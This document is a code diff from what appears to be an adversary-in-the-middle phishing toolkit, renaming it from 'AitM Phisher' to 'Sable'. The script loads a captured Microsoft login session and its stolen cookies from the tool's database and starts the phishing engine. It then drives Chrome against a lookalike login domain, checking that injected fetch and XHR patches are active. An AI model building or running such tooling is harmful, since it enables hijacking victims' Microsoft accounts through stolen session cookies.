@@ -21,14 +21,14 @@ _https.request = function (opts, cb) {
 };
 
 const APPDATA = process.env.APPDATA;
-const setup = JSON.parse(fs.readFileSync(path.join(APPDATA, 'AitM Phisher', 'data', 'setup.json'), 'utf8'));
+const setup = JSON.parse(fs.readFileSync(path.join(APPDATA, 'Sable', 'data', 'setup.json'), 'utf8'));
 const BASE = setup.baseDomain;
 const PORT = setup.httpsPort;
 const CHROME = process.env.CHROME_PATH || 'C:\\Program Files\\Google\\Chrome\\Application\\chrome.exe';
 const CDP = Number(process.env.CDP_PORT || 9444);
 const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
 
-const appDb = new Database(path.join(APPDATA, 'AitM Phisher', 'data', 'aitm.sqlite'), { readonly: true });
+const appDb = new Database(path.join(APPDATA, 'Sable', 'data', 'sable.sqlite'), { readonly: true });
 const session = appDb.prepare("SELECT * FROM sessions WHERE phishlet='microsoft' AND status='captured' ORDER BY last_seen DESC LIMIT 1").get();
 const snap = appDb.prepare('SELECT * FROM snapshots WHERE session_id=? ORDER BY at DESC LIMIT 1').get(session.id);
 const cookies = JSON.parse(snap.cookies_json);
@@ -39,7 +39,7 @@ appDb.close();
   fs.rmSync(dataDir, { recursive: true, force: true });
   const engine = new Engine({
     root: path.resolve(__dirname, '..'), dataDir,
-    certDir: path.join(APPDATA, 'AitM Phisher', 'certs'),
+    certDir: path.join(APPDATA, 'Sable', 'certs'),
     phishletDir: path.resolve(__dirname, '..', 'phishlets'),
     baseDomain: BASE, httpsPort: PORT, httpPort: setup.httpPort, openExternal: async () => {}
   });
@@ -53,7 +53,7 @@ appDb.close();
   console.log('target     :', live.target);
 
   if (!fs.existsSync(CHROME)) { console.error('no chrome'); process.exit(1); }
-  const profile = path.join(os.tmpdir(), 'aitm-live-' + Math.random().toString(36).slice(2, 8));
+  const profile = path.join(os.tmpdir(), 'sable-live-' + Math.random().toString(36).slice(2, 8));
   const UA = 'Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36';
   const extraArgs = process.env.SIM_REMOTE
     ? ['--host-resolver-rules=MAP login.microsoftonline.com 40.126.62.132, MAP login.microsoft.com 40.126.62.132, MAP login.windows.net 40.126.62.132']
@@ -104,7 +104,7 @@ appDb.close();
     wellKnownFetch: await evalJs(`fetch('https://login.bobelocks.com:8443/organizations/v2.0/.well-known/openid-configuration',{credentials:'include'}).then(r=>r.status+' :: '+r.text()).catch(e=>'FETCH ERR '+e.message).then(t=>String(t).slice(0,160))`),
     defaultScopes: await evalJs(`JSON.stringify((document.documentElement.outerHTML.match(/https?:\\/\\/[^"'\\s<>]+?\\.default/g)||[]).slice(0,6))`),
     scriptHosts: await evalJs(`JSON.stringify([...new Set([...document.scripts].map(s=>{try{return new URL(s.src).host}catch(e){return ''}}).filter(Boolean))].slice(0,8))`),
-    injectProbe: await evalJs(`JSON.stringify({ fluent: !!window.__aitmFluent, fetchPatched: /discovery\\/instance/.test(String(window.fetch)), xhrPatched: /discovery\\/instance/.test(String(XMLHttpRequest.prototype.open)), meta: (document.querySelector('meta[name="aadAuthorityUrl"]')||{}).content || null })`),
+    injectProbe: await evalJs(`JSON.stringify({ fluent: !!window.__sableFluent, fetchPatched: /discovery\\/instance/.test(String(window.fetch)), xhrPatched: /discovery\\/instance/.test(String(XMLHttpRequest.prototype.open)), meta: (document.querySelector('meta[name="aadAuthorityUrl"]')||{}).content || null })`),
     officeRefs: await evalJs(`JSON.stringify([...new Set((document.documentElement.outerHTML.match(/outlook\\.office\\.com/g)||[]))].length)`)
   };
   console.log('\n=== browser result ===');
